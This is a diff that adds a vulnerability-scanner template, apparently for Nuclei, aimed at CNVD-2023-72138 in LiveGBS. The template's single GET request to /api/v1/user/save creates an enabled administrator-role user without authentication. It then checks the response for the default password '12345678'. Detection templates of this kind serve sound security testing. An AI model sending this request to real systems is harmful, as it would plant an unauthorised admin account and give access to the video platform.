@@ -1,0 +1,30 @@
+id: CNVD-2023-72138
+info:
+  name: LiveGBS user/save - Logical Flaw
+  severity: high
+  tags:
+  - cnvd
+  - cnvd2023
+  - livegbs
+  - info-leak
+  - vuln
+requests:
+- method: GET
+  path:
+  - "{{BaseURL}}/api/v1/user/save?ID=&Username={{user}}&Role=\u7BA1\u7406\u5458&Enable=true"
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"DefaultUserPassword": "12345678"'
+    - ID
+  - type: word
+    part: all
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
